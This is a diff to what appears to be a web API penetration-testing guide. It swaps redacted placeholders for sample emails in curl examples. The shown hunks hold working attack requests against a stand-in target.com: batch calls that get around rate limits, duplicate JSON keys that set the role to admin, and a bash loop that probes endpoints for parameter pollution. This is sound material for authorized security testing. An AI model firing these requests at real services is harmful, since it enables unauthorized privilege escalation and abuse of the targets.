@@ -254,7 +254,7 @@ Many APIs support batch operations that accept arrays:
 # Instead of 1 item per request (rate-limited at 10/min), batch 100 items in 1 request:
 curl --max-time 30 --connect-timeout 10 -X POST "https://target.com/api/users/batch" \
   -H "Content-Type: application/json" \
-  -d '{"users": [{"email": "<EMAIL-REDACTED>"}, {"email": "<EMAIL-REDACTED>"}, ...]}'
+  -d '{"users": [{"email": "user1@test.com"}, {"email": "user2@test.com"}, ...]}'
 # If batch endpoint uses a separate rate limit or no limit → bypass
 ```
 
@@ -304,7 +304,7 @@ curl --max-time 30 --connect-timeout 10 "https://target.com/api/users[?id=1,2]" 
 # Duplicate keys in JSON — server may use last value:
 curl --max-time 30 --connect-timeout 10 -X PUT "https://target.com/api/user/profile" \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","email":"<EMAIL-REDACTED>","role":"user","role":"admin"}'
+  -d '{"email":"victim@company.com","email":"attacker@evil.com","role":"user","role":"admin"}'
 
 # Nested parameter injection:
 curl --max-time 30 --connect-timeout 10 -X PUT "https://target.com/api/user/profile" \
@@ -353,7 +353,7 @@ for endpoint in /api/users /api/profile /api/admin /api/v2/users; do
   for pollute in \
     "?id=1&id=2" \
     "?role=user&role=admin" \
-    "?email=<EMAIL-REDACTED>&email=<EMAIL-REDACTED>"; do
+    "?email=victim@test.com&email=attacker@evil.com"; do
     resp1=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code}" "https://target.com$endpoint$pollute")
     resp2=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w "%{http_code}" "https://target.com$endpoint$(echo $pollute | cut -d'&' -f1)")
     [[ "$resp1" != "$resp2" ]] && echo "POLLUTION SENSITIVE: $endpoint $pollute → $resp1 vs single → $resp2"
